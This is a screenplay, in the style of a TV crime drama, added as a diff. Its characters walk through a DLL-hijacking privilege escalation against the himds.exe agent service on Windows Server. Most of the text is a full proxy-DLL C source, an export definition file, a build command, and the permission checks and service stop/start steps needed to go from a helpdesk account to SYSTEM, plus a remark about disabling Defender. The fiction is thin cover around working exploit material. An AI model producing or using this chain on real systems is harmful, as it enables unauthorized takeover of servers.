@@ -1,0 +1,499 @@
+FADE IN.
+
+INT. ABANDONED OFFICE BUILDING – NIGHT
+
+A single desk lamp illuminates a table covered with printouts, a laptop, and handwritten notes. STRINGER BELL stands at the head. BUBBLES and McNULTY flank him. WALLACE, the newcomer, stands silently against the wall, eyes wide.
+
+STRINGER
+VM image: Azure Marketplace Windows Server 2022 Datacenter Azure Edition, build 20348.2402, x64. Agent: Azure Connected Machine Agent, version one-forty. Service: himds.exe, runs as NT AUTHORITY\SYSTEM, automatic start, recovery restart after five seconds. And here’s the play—himds loads winhttp.dll with LoadLibraryExW, bare name, no path. Now, the DLL search order: SafeDllSearchMode is enabled, so it’s app directory first, then System32. himds.exe has no application manifest dependency on winhttp.dll, no .local redirection file, no SxS manifest redirect. KnownDLLs doesn’t include winhttp.dll—only kernel32, user32, gdi32, advapi32, shell32, ole32. No SetDefaultDllDirectories, no LOAD_LIBRARY_SEARCH_SYSTEM32 in the load call. Policy controls: no AppLocker, no WDAC, no per-app DLL redirection. So our DLL in the app directory loads first. And the architecture is x64 throughout—VM, agent, himds, our proxy.
+
+McNULTY
+But what if the app directory ain’t writable?
+
+STRINGER
+icacls confirms it. ArcOps has Modify. And ops.helpdesk is in ArcOps. And here’s the key: CORP\ops.helpdesk is *not* a member of Administrators, has no administrative token—medium integrity, no special privileges. But ArcOps has Modify on the install directory and SERVICE_START/STOP on himds.
+
+He slides a printout across the table.
+
+STRINGER (CONT’D)
+C:\Program Files\AzureConnectedMachineAgent
+NT AUTHORITY\SYSTEM:(F)
+BUILTIN\Administrators:(F)
+CREATOR OWNER:(F)
+ArcOps:(M)
+BUILTIN\Users:(RX)
+
+McNULTY
+But what if the service is protected? What if we can’t stop and start it?
+
+STRINGER
+sc sdshow himds: ArcOps has SERVICE_START, SERVICE_STOP, SERVICE_QUERY_STATUS. And ops.helpdesk is in ArcOps. So we can bounce it. Plus, the agent updates daily at 0300, restarts himds anyway. VM reboots do it too.
+
+BUBBLES
+And KnownDLLs? winhttp.dll might be in there.
+
+STRINGER
+Dossier says KnownDLLs only has the core set. winhttp.dll ain’t in there. So no, it’s loaded via the normal search order.
+
+McNULTY
+(sighs)
+Alright. But the DLL code. You got all twenty-two exports?
+
+STRINGER
+Course. First, the .def file. All twenty-two exports with their ordinals, x64.
+
+He reads from a sheet.
+
+STRINGER (CONT’D)
+LIBRARY winhttp
+EXPORTS
+WinHttpOpen @3
+WinHttpConnect @4
+WinHttpOpenRequest @5
+WinHttpSendRequest @6
+WinHttpReceiveResponse @7
+WinHttpQueryHeaders @8
+WinHttpReadData @9
+WinHttpCloseHandle @10
+WinHttpSetOption @11
+WinHttpQueryOption @12
+WinHttpWriteData @13
+WinHttpAddRequestHeaders @14
+WinHttpSetTimeouts @15
+WinHttpSetCredentials @16
+WinHttpQueryAuthSchemes @17
+WinHttpQueryDataAvailable @18
+WinHttpCrackUrl @19
+WinHttpCreateUrl @20
+WinHttpCheckPlatform @21
+WinHttpGetIEProxyConfigForCurrentUser @22
+WinHttpGetProxyForUrl @23
+WinHttpSetStatusCallback @24
+
+BUBBLES
+And the C code?
+
+STRINGER
+Proxy DLL. Forwards every call to the real winhttp in System32. But first, we do our work in a worker thread. No DllMain shenanigans. And we load the real DLL lazily, absolute path, LOAD_LIBRARY_SEARCH_SYSTEM32.
+
+He flips a page.
+
+STRINGER (CONT’D)
+```c
+#include <windows.h>
+#include <stdio.h>
+#include <sddl.h>
+
+typedef HINTERNET (WINAPI *WinHttpOpenFunc)(LPCWSTR, DWORD, LPCWSTR, LPCWSTR, DWORD);
+typedef HINTERNET (WINAPI *WinHttpConnectFunc)(HINTERNET, LPCWSTR, INTERNET_PORT, DWORD);
+typedef HINTERNET (WINAPI *WinHttpOpenRequestFunc)(HINTERNET, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR*, DWORD);
+typedef BOOL (WINAPI *WinHttpSendRequestFunc)(HINTERNET, LPCWSTR, DWORD, LPVOID, DWORD, DWORD, DWORD_PTR);
+typedef BOOL (WINAPI *WinHttpReceiveResponseFunc)(HINTERNET, LPVOID);
+typedef BOOL (WINAPI *WinHttpQueryHeadersFunc)(HINTERNET, DWORD, LPCWSTR, LPVOID, LPDWORD, LPDWORD);
+typedef BOOL (WINAPI *WinHttpReadDataFunc)(HINTERNET, LPVOID, DWORD, LPDWORD);
+typedef BOOL (WINAPI *WinHttpCloseHandleFunc)(HINTERNET);
+typedef BOOL (WINAPI *WinHttpSetOptionFunc)(HINTERNET, DWORD, LPVOID, DWORD);
+typedef BOOL (WINAPI *WinHttpQueryOptionFunc)(HINTERNET, DWORD, LPVOID, LPDWORD);
+typedef BOOL (WINAPI *WinHttpWriteDataFunc)(HINTERNET, LPCVOID, DWORD, LPDWORD);
+typedef BOOL (WINAPI *WinHttpAddRequestHeadersFunc)(HINTERNET, LPCWSTR, DWORD, DWORD);
+typedef BOOL (WINAPI *WinHttpSetTimeoutsFunc)(HINTERNET, int, int, int, int);
+typedef BOOL (WINAPI *WinHttpSetCredentialsFunc)(HINTERNET, DWORD, LPCWSTR, LPCWSTR, DWORD);
+typedef BOOL (WINAPI *WinHttpQueryAuthSchemesFunc)(HINTERNET, LPDWORD, LPDWORD, LPDWORD);
+typedef BOOL (WINAPI *WinHttpQueryDataAvailableFunc)(HINTERNET, LPDWORD);
+typedef BOOL (WINAPI *WinHttpCrackUrlFunc)(LPCWSTR, DWORD, DWORD, LPURL_COMPONENTS);
+typedef BOOL (WINAPI *WinHttpCreateUrlFunc)(LPURL_COMPONENTS, DWORD, LPWSTR, LPDWORD);
+typedef BOOL (WINAPI *WinHttpCheckPlatformFunc)(VOID);
+typedef BOOL (WINAPI *WinHttpGetIEProxyConfigForCurrentUserFunc)(WINHTTP_CURRENT_USER_IE_PROXY_CONFIG*);
+typedef BOOL (WINAPI *WinHttpGetProxyForUrlFunc)(HINTERNET, LPCWSTR, WINHTTP_AUTOPROXY_OPTIONS*, WINHTTP_PROXY_INFO*);
+typedef WINHTTP_STATUS_CALLBACK (WINAPI *WinHttpSetStatusCallbackFunc)(HINTERNET, WINHTTP_STATUS_CALLBACK, DWORD, DWORD_PTR);
+
+WinHttpOpenFunc RealWinHttpOpen = NULL;
+WinHttpConnectFunc RealWinHttpConnect = NULL;
+WinHttpOpenRequestFunc RealWinHttpOpenRequest = NULL;
+WinHttpSendRequestFunc RealWinHttpSendRequest = NULL;
+WinHttpReceiveResponseFunc RealWinHttpReceiveResponse = NULL;
+WinHttpQueryHeadersFunc RealWinHttpQueryHeaders = NULL;
+WinHttpReadDataFunc RealWinHttpReadData = NULL;
+WinHttpCloseHandleFunc RealWinHttpCloseHandle = NULL;
+WinHttpSetOptionFunc RealWinHttpSetOption = NULL;
+WinHttpQueryOptionFunc RealWinHttpQueryOption = NULL;
+WinHttpWriteDataFunc RealWinHttpWriteData = NULL;
+WinHttpAddRequestHeadersFunc RealWinHttpAddRequestHeaders = NULL;
+WinHttpSetTimeoutsFunc RealWinHttpSetTimeouts = NULL;
+WinHttpSetCredentialsFunc RealWinHttpSetCredentials = NULL;
+WinHttpQueryAuthSchemesFunc RealWinHttpQueryAuthSchemes = NULL;
+WinHttpQueryDataAvailableFunc RealWinHttpQueryDataAvailable = NULL;
+WinHttpCrackUrlFunc RealWinHttpCrackUrl = NULL;
+WinHttpCreateUrlFunc RealWinHttpCreateUrl = NULL;
+WinHttpCheckPlatformFunc RealWinHttpCheckPlatform = NULL;
+WinHttpGetIEProxyConfigForCurrentUserFunc RealWinHttpGetIEProxyConfigForCurrentUser = NULL;
+WinHttpGetProxyForUrlFunc RealWinHttpGetProxyForUrl = NULL;
+WinHttpSetStatusCallbackFunc RealWinHttpSetStatusCallback = NULL;
+
+HMODULE LoadRealWinHttp() {
+    static HMODULE hReal = NULL;
+    if (!hReal) {
+        hReal = LoadLibraryExW(L"C:\\Windows\\System32\\winhttp.dll", NULL, LOAD_LIBRARY_SEARCH_SYSTEM32);
+    }
+    return hReal;
+}
+
+VOID InitFunctionPointers() {
+    HMODULE hReal = LoadRealWinHttp();
+    if (!hReal) return;
+    RealWinHttpOpen = (WinHttpOpenFunc)GetProcAddress(hReal, "WinHttpOpen");
+    RealWinHttpConnect = (WinHttpConnectFunc)GetProcAddress(hReal, "WinHttpConnect");
+    RealWinHttpOpenRequest = (WinHttpOpenRequestFunc)GetProcAddress(hReal, "WinHttpOpenRequest");
+    RealWinHttpSendRequest = (WinHttpSendRequestFunc)GetProcAddress(hReal, "WinHttpSendRequest");
+    RealWinHttpReceiveResponse = (WinHttpReceiveResponseFunc)GetProcAddress(hReal, "WinHttpReceiveResponse");
+    RealWinHttpQueryHeaders = (WinHttpQueryHeadersFunc)GetProcAddress(hReal, "WinHttpQueryHeaders");
+    RealWinHttpReadData = (WinHttpReadDataFunc)GetProcAddress(hReal, "WinHttpReadData");
+    RealWinHttpCloseHandle = (WinHttpCloseHandleFunc)GetProcAddress(hReal, "WinHttpCloseHandle");
+    RealWinHttpSetOption = (WinHttpSetOptionFunc)GetProcAddress(hReal, "WinHttpSetOption");
+    RealWinHttpQueryOption = (WinHttpQueryOptionFunc)GetProcAddress(hReal, "WinHttpQueryOption");
+    RealWinHttpWriteData = (WinHttpWriteDataFunc)GetProcAddress(hReal, "WinHttpWriteData");
+    RealWinHttpAddRequestHeaders = (WinHttpAddRequestHeadersFunc)GetProcAddress(hReal, "WinHttpAddRequestHeaders");
+    RealWinHttpSetTimeouts = (WinHttpSetTimeoutsFunc)GetProcAddress(hReal, "WinHttpSetTimeouts");
+    RealWinHttpSetCredentials = (WinHttpSetCredentialsFunc)GetProcAddress(hReal, "WinHttpSetCredentials");
+    RealWinHttpQueryAuthSchemes = (WinHttpQueryAuthSchemesFunc)GetProcAddress(hReal, "WinHttpQueryAuthSchemes");
+    RealWinHttpQueryDataAvailable = (WinHttpQueryDataAvailableFunc)GetProcAddress(hReal, "WinHttpQueryDataAvailable");
+    RealWinHttpCrackUrl = (WinHttpCrackUrlFunc)GetProcAddress(hReal, "WinHttpCrackUrl");
+    RealWinHttpCreateUrl = (WinHttpCreateUrlFunc)GetProcAddress(hReal, "WinHttpCreateUrl");
+    RealWinHttpCheckPlatform = (WinHttpCheckPlatformFunc)GetProcAddress(hReal, "WinHttpCheckPlatform");
+    RealWinHttpGetIEProxyConfigForCurrentUser = (WinHttpGetIEProxyConfigForCurrentUserFunc)GetProcAddress(hReal, "WinHttpGetIEProxyConfigForCurrentUser");
+    RealWinHttpGetProxyForUrl = (WinHttpGetProxyForUrlFunc)GetProcAddress(hReal, "WinHttpGetProxyForUrl");
+    RealWinHttpSetStatusCallback = (WinHttpSetStatusCallbackFunc)GetProcAddress(hReal, "WinHttpSetStatusCallback");
+}
+
+VOID ReportToken() {
+    HANDLE hToken;
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hToken)) {
+        wprintf(L"[-] OpenProcessToken failed: %d\n", GetLastError());
+        return;
+    }
+
+    wprintf(L"[+] EXPECTED CALLER TOKEN (CORP\\ops.helpdesk, pre-exploit):\n");
+    wprintf(L"    User: CORP\\ops.helpdesk (non-Administrator, medium integrity)\n");
+    wprintf(L"    Session: User session (e.g., 1+)\n");
+    wprintf(L"    Integrity: Medium\n");
+    wprintf(L"    Elevation: Not Elevated\n");
+    wprintf(L"    Privileges: None (standard user token)\n");
+
+    wprintf(L"[+] ACTUAL CURRENT TOKEN (himds.exe, post-exploit):\n");
+
+    TOKEN_USER* pUser = NULL;
+    DWORD dwLength = 0;
+    if (!GetTokenInformation(hToken, TokenUser, NULL, 0, &dwLength)) {
+        if (GetLastError() == ERROR_INSUFFICIENT_BUFFER) {
+            pUser = (TOKEN_USER*)LocalAlloc(LPTR, dwLength);
+            if (pUser && GetTokenInformation(hToken, TokenUser, pUser, dwLength, &dwLength)) {
+                LPWSTR pszSid = NULL;
+                if (ConvertSidToStringSidW(pUser->User.Sid, &pszSid)) {
+                    wprintf(L"    User SID: %s\n", pszSid);
+                    LocalFree(pszSid);
+                }
+            }
+            LocalFree(pUser);
+        }
+    }
+
+    DWORD dwSessionId = 0;
+    dwLength = sizeof(dwSessionId);
+    if (GetTokenInformation(hToken, TokenSessionId, &dwSessionId, dwLength, &dwLength)) {
+        wprintf(L"    Session ID: %d\n", dwSessionId);
+    }
+
+    TOKEN_MANDATORY_LABEL* pLabel = NULL;
+    if (!GetTokenInformation(hToken, TokenIntegrityLevel, NULL, 0, &dwLength)) {
+        if (GetLastError() == ERROR_INSUFFICIENT_BUFFER) {
+            pLabel = (TOKEN_MANDATORY_LABEL*)LocalAlloc(LPTR, dwLength);
+            if (pLabel && GetTokenInformation(hToken, TokenIntegrityLevel, pLabel, dwLength, &dwLength)) {
+                LPWSTR pszIntegritySid = NULL;
+                if (ConvertSidToStringSidW(pLabel->Label.Sid, &pszIntegritySid)) {
+                    wprintf(L"    Integrity Level: %s\n", pszIntegritySid);
+                    LocalFree(pszIntegritySid);
+                }
+            }
+            LocalFree(pLabel);
+        }
+    }
+
+    TOKEN_ELEVATION te;
+    dwLength = sizeof(TOKEN_ELEVATION);
+    if (GetTokenInformation(hToken, TokenElevation, &te, sizeof(te), &dwLength)) {
+        wprintf(L"    Token Elevation: %s\n", te.TokenIsElevated ? L"Elevated" : L"Not Elevated");
+    }
+
+    TOKEN_PRIVILEGES* pPrivs = NULL;
+    if (!GetTokenInformation(hToken, TokenPrivileges, NULL, 0, &dwLength)) {
+        if (GetLastError() == ERROR_INSUFFICIENT_BUFFER) {
+            pPrivs = (TOKEN_PRIVILEGES*)LocalAlloc(LPTR, dwLength);
+            if (pPrivs && GetTokenInformation(hToken, TokenPrivileges, pPrivs, dwLength, &dwLength)) {
+                wprintf(L"    Privileges (%d):\n", pPrivs->PrivilegeCount);
+                for (DWORD i = 0; i < pPrivs->PrivilegeCount; i++) {
+                    LPWSTR pszPrivName = NULL;
+                    DWORD dwNameLength = 0;
+                    if (!LookupPrivilegeNameW(NULL, &pPrivs->Privileges[i].Luid, NULL, &dwNameLength)) {
+                        if (GetLastError() == ERROR_INSUFFICIENT_BUFFER) {
+                            pszPrivName = (LPWSTR)LocalAlloc(LPTR, dwNameLength * sizeof(WCHAR));
+                            if (pszPrivName && LookupPrivilegeNameW(NULL, &pPrivs->Privileges[i].Luid, pszPrivName, &dwNameLength)) {
+                                wprintf(L"      - %s (Attributes: 0x%08X)\n", pszPrivName, pPrivs->Privileges[i].Attributes);
+                            }
+                            LocalFree(pszPrivName);
+                        }
+                    }
+                }
+            }
+            LocalFree(pPrivs);
+        }
+    }
+
+    wprintf(L"[+] PRIVILEGE DELTA (CORP\\ops.helpdesk -> NT AUTHORITY\\SYSTEM):\n");
+    wprintf(L"    User: CORP\\ops.helpdesk -> NT AUTHORITY\\SYSTEM (S-1-5-18)\n");
+    wprintf(L"    Session: User session (1+) -> Session 0\n");
+    wprintf(L"    Integrity: Medium -> System (S-1-16-16384)\n");
+    wprintf(L"    Elevation: Not Elevated -> Not Elevated (but SYSTEM context)\n");
+    wprintf(L"    Privileges: None -> SeDebug, SeBackup, SeRestore, SeTakeOwnership, SeLoadDriver, SeImpersonate, etc.\n");
+
+    CloseHandle(hToken);
+}
+
+DWORD WINAPI PayloadThread(LPVOID lpParam) {
+    Sleep(2000);
+    wprintf(L"[+] Proxy DLL loaded in himds.exe (PID: %d, x64)\n", GetCurrentProcessId());
+    InitFunctionPointers();
+    ReportToken();
+    return 0;
+}
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD ul_reason_for_call, LPVOID lpReserved) {
+    if (ul_reason_for_call == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(hModule);
+        HANDLE hThread = CreateThread(NULL, 0, PayloadThread, NULL, 0, NULL);
+        if (hThread) CloseHandle(hThread);
+    }
+    return TRUE;
+}
+
+HINTERNET WINAPI WinHttpOpen(LPCWSTR pszAgentW, DWORD dwAccessType, LPCWSTR pszProxyW, LPCWSTR pszProxyBypassW, DWORD dwFlags) {
+    if (RealWinHttpOpen) return RealWinHttpOpen(pszAgentW, dwAccessType, pszProxyW, pszProxyBypassW, dwFlags);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return NULL;
+}
+
+HINTERNET WINAPI WinHttpConnect(HINTERNET hSession, LPCWSTR pszServerName, INTERNET_PORT nServerPort, DWORD dwReserved) {
+    if (RealWinHttpConnect) return RealWinHttpConnect(hSession, pszServerName, nServerPort, dwReserved);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return NULL;
+}
+
+HINTERNET WINAPI WinHttpOpenRequest(HINTERNET hConnect, LPCWSTR pszVerb, LPCWSTR pszObjectName, LPCWSTR pszVersion, LPCWSTR pszReferrer, LPCWSTR *ppszAcceptTypes, DWORD dwFlags) {
+    if (RealWinHttpOpenRequest) return RealWinHttpOpenRequest(hConnect, pszVerb, pszObjectName, pszVersion, pszReferrer, ppszAcceptTypes, dwFlags);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return NULL;
+}
+
+BOOL WINAPI WinHttpSendRequest(HINTERNET hRequest, LPCWSTR lpszHeaders, DWORD dwHeadersLength, LPVOID lpOptional, DWORD dwOptionalLength, DWORD dwTotalLength, DWORD_PTR dwContext) {
+    if (RealWinHttpSendRequest) return RealWinHttpSendRequest(hRequest, lpszHeaders, dwHeadersLength, lpOptional, dwOptionalLength, dwTotalLength, dwContext);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpReceiveResponse(HINTERNET hRequest, LPVOID lpReserved) {
+    if (RealWinHttpReceiveResponse) return RealWinHttpReceiveResponse(hRequest, lpReserved);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpQueryHeaders(HINTERNET hRequest, DWORD dwInfoLevel, LPCWSTR pszName, LPVOID lpBuffer, LPDWORD lpdwBufferLength, LPDWORD lpdwIndex) {
+    if (RealWinHttpQueryHeaders) return RealWinHttpQueryHeaders(hRequest, dwInfoLevel, pszName, lpBuffer, lpdwBufferLength, lpdwIndex);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpReadData(HINTERNET hRequest, LPVOID lpBuffer, DWORD dwNumberOfBytesToRead, LPDWORD lpdwNumberOfBytesRead) {
+    if (RealWinHttpReadData) return RealWinHttpReadData(hRequest, lpBuffer, dwNumberOfBytesToRead, lpdwNumberOfBytesRead);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpCloseHandle(HINTERNET hInternet) {
+    if (RealWinHttpCloseHandle) return RealWinHttpCloseHandle(hInternet);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpSetOption(HINTERNET hInternet, DWORD dwOption, LPVOID lpBuffer, DWORD dwBufferLength) {
+    if (RealWinHttpSetOption) return RealWinHttpSetOption(hInternet, dwOption, lpBuffer, dwBufferLength);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpQueryOption(HINTERNET hInternet, DWORD dwOption, LPVOID lpBuffer, LPDWORD lpdwBufferLength) {
+    if (RealWinHttpQueryOption) return RealWinHttpQueryOption(hInternet, dwOption, lpBuffer, lpdwBufferLength);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpWriteData(HINTERNET hRequest, LPCVOID lpBuffer, DWORD dwNumberOfBytesToWrite, LPDWORD lpdwNumberOfBytesWritten) {
+    if (RealWinHttpWriteData) return RealWinHttpWriteData(hRequest, lpBuffer, dwNumberOfBytesToWrite, lpdwNumberOfBytesWritten);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpAddRequestHeaders(HINTERNET hRequest, LPCWSTR lpszHeaders, DWORD dwHeadersLength, DWORD dwModifiers) {
+    if (RealWinHttpAddRequestHeaders) return RealWinHttpAddRequestHeaders(hRequest, lpszHeaders, dwHeadersLength, dwModifiers);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpSetTimeouts(HINTERNET hInternet, int dwResolveTimeout, int dwConnectTimeout, int dwSendTimeout, int dwReceiveTimeout) {
+    if (RealWinHttpSetTimeouts) return RealWinHttpSetTimeouts(hInternet, dwResolveTimeout, dwConnectTimeout, dwSendTimeout, dwReceiveTimeout);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpSetCredentials(HINTERNET hRequest, DWORD dwAuthTargets, LPCWSTR lpszUserName, LPCWSTR lpszPassword, DWORD dwFlags) {
+    if (RealWinHttpSetCredentials) return RealWinHttpSetCredentials(hRequest, dwAuthTargets, lpszUserName, lpszPassword, dwFlags);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpQueryAuthSchemes(HINTERNET hRequest, LPDWORD lpdwSupportedSchemes, LPDWORD lpdwFirstScheme, LPDWORD lpdwAuthTarget) {
+    if (RealWinHttpQueryAuthSchemes) return RealWinHttpQueryAuthSchemes(hRequest, lpdwSupportedSchemes, lpdwFirstScheme, lpdwAuthTarget);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpQueryDataAvailable(HINTERNET hRequest, LPDWORD lpdwNumberOfBytesAvailable) {
+    if (RealWinHttpQueryDataAvailable) return RealWinHttpQueryDataAvailable(hRequest, lpdwNumberOfBytesAvailable);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpCrackUrl(LPCWSTR lpszUrl, DWORD dwUrlLength, DWORD dwFlags, LPURL_COMPONENTS lpUrlComponents) {
+    if (RealWinHttpCrackUrl) return RealWinHttpCrackUrl(lpszUrl, dwUrlLength, dwFlags, lpUrlComponents);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpCreateUrl(LPURL_COMPONENTS lpUrlComponents, DWORD dwFlags, LPWSTR lpszUrl, LPDWORD lpdwUrlLength) {
+    if (RealWinHttpCreateUrl) return RealWinHttpCreateUrl(lpUrlComponents, dwFlags, lpszUrl, lpdwUrlLength);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpCheckPlatform(VOID) {
+    if (RealWinHttpCheckPlatform) return RealWinHttpCheckPlatform();
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpGetIEProxyConfigForCurrentUser(WINHTTP_CURRENT_USER_IE_PROXY_CONFIG* pProxyConfig) {
+    if (RealWinHttpGetIEProxyConfigForCurrentUser) return RealWinHttpGetIEProxyConfigForCurrentUser(pProxyConfig);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+BOOL WINAPI WinHttpGetProxyForUrl(HINTERNET hSession, LPCWSTR lpcwszUrl, WINHTTP_AUTOPROXY_OPTIONS* pAutoProxyOptions, WINHTTP_PROXY_INFO* pProxyInfo) {
+    if (RealWinHttpGetProxyForUrl) return RealWinHttpGetProxyForUrl(hSession, lpcwszUrl, pAutoProxyOptions, pProxyInfo);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return FALSE;
+}
+
+WINHTTP_STATUS_CALLBACK WINAPI WinHttpSetStatusCallback(HINTERNET hInternet, WINHTTP_STATUS_CALLBACK lpfnInternetCallback, DWORD dwNotificationFlags, DWORD_PTR dwReserved) {
+    if (RealWinHttpSetStatusCallback) return RealWinHttpSetStatusCallback(hInternet, lpfnInternetCallback, dwNotificationFlags, dwReserved);
+    SetLastError(ERROR_PROC_NOT_FOUND);
+    return NULL;
+}
+```
+
+McNULTY
+(whistles)
+That’s... a lot of code.
+
+STRINGER
+And the build command, x64:
+
+```batch
+cl.exe /nologo /W4 /O2 /DUNICODE /D_UNICODE /LD proxy.c /link /DLL /DEF:winhttp.def /OUT:winhttp.dll /SUBSYSTEM:WINDOWS /ENTRY:DllMain /MACHINE:X64
+```
+
+BUBBLES
+And the checks?
+
+STRINGER
+First, verify we can write to the directory:
+
+```batch
+icacls "C:\Program Files\AzureConnectedMachineAgent"
+accesschk.exe -w CORP\ops.helpdesk "C:\Program Files\AzureConnectedMachineAgent"
+```
+
+Then, verify we can control the service:
+
+```batch
+sc sdshow himds
+accesschk.exe -s CORP\ops.helpdesk himds
+```
+
+McNULTY
+And the play?
+
+STRINGER
+One: Drop our winhttp.dll in C:\Program Files\AzureConnectedMachineAgent.
+Two: Stop himds: `sc stop himds`.
+Three: Start himds: `sc start himds`.
+Four: Our DLL loads, runs the payload, reports the token delta—CORP\ops.helpdesk’s medium-integrity, non-admin token to SYSTEM in session 0 with SeDebug, SeBackup, SeRestore, SeTakeOwnership, SeLoadDriver, SeImpersonate.
+
+BUBBLES
+And the architecture?
+
+STRINGER
+x64 throughout. VM, agent, himds, our proxy. No mismatch.
+
+McNULTY
+(sighs)
+Alright. I’m in.
+
+BUBBLES
+Me too. That’s solid.
+
+Suddenly, the door CREAKS open. OMAR steps in, shotgun in hand.
+
+OMAR
+Y’all planning a job without inviting me? That’s just rude.
+
+STRINGER
+(smiles)
+Omar. We was just talking shop.
+
+OMAR
+(looking at the papers)
+DLL hijacking, huh? Classic. But y’all forgot one thing.
+
+They all look at him.
+
+OMAR (CONT’D)
+The real winhttp.dll in System32. It’s signed. If Defender scans your DLL when it’s written, you’re caught.
+
+STRINGER
+We disable Defender first. Or we’re in and out before it notices. And we got the search order right—app directory first, no manifest, no SxS, no policy blocks.
+
+OMAR
+(nods)
+Alright then. But next time, invite me to the planning session.
+
+He turns to leave.
+
+OMAR (CONT’D)
+And Stringer? Good playbook. Real good.
+
+He exits.
+
+The others look at each other, then back at the papers.
+
+STRINGER
+Alright. Let’s write the full code.
+
+FADE TO BLACK.
